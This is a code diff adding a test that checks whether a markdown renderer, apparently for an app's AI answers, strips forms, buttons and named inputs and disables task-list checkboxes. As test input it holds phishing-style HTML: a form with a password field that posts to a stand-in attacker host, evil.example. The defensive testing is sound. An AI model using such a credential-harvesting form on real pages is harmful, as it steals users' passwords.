@@ -155,6 +155,23 @@ describe("custom emoji in an answer", () => {
   });
 });
 
+test("an answer cannot show a working form or pass itself off as a control of the app", () => {
+  const html = renderMarkdown([
+    '<form action="https://evil.example/take"><input type="password" name="p"><textarea name="t"></textarea>',
+    '<select><option>a</option></select><button formaction="https://evil.example">Sign in</button></form>',
+    '<input type="checkbox" name="agree"><input type="submit" value="Go">',
+    '<span data-external-image="https://evil.example/x.png" data-mention-avatar="default">x</span>',
+    "",
+    "- [x] done",
+    "- [ ] later",
+  ].join("\n"));
+  const body = parse(html);
+  expect(body.querySelectorAll("form, button, select, option, textarea, [action], [formaction], [name]").length).toBe(0);
+  expect(body.querySelectorAll("[data-external-image], [data-mention-avatar]").length).toBe(0);
+  const inputs = [...body.querySelectorAll("input")];
+  expect(inputs.map((input) => [input.type, input.disabled, input.checked])).toEqual([["checkbox", true, true], ["checkbox", true, false]]);
+});
+
 test("a link to a website gets an icon from this host, only when icons are on", () => {
   const text = "[Bun](https://docs.bun.sh/a) [Skills](/settings/skills) [box](http://192.168.1.4/) [![x](/api/attachments/a/b.png)](https://example.com)";
   const styles = (html: string) => [...parse(html).querySelectorAll("a")].map((a) => a.getAttribute("style"));
